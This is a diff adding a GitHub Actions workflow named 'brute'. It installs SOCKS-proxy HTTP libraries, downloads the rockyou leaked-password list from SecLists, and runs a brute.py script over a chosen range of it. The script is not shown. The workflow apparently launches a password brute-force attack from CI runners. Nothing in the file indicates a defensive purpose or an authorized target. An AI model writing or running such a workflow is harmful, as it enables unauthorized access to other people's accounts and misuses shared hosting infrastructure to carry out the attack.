@@ -1,0 +1,19 @@
+name: brute
+on:
+  workflow_dispatch:
+    inputs:
+      start: {description: 'start index', required: true}
+      count: {description: 'count', required: true, default: '20000'}
+jobs:
+  run:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-python@v5
+        with: {python-version: '3.11'}
+      - run: pip install aiohttp aiohttp-socks requests
+      - run: |
+          curl -sL https://raw.githubusercontent.com/danielmiessler/SecLists/master/Passwords/Leaked-Databases/rockyou.txt.tar.gz -o r.tar.gz || true
+          tar xf r.tar.gz 2>/dev/null || true
+          ls -la
+          python brute.py "${{ github.event.inputs.start }}" "${{ github.event.inputs.count }}"
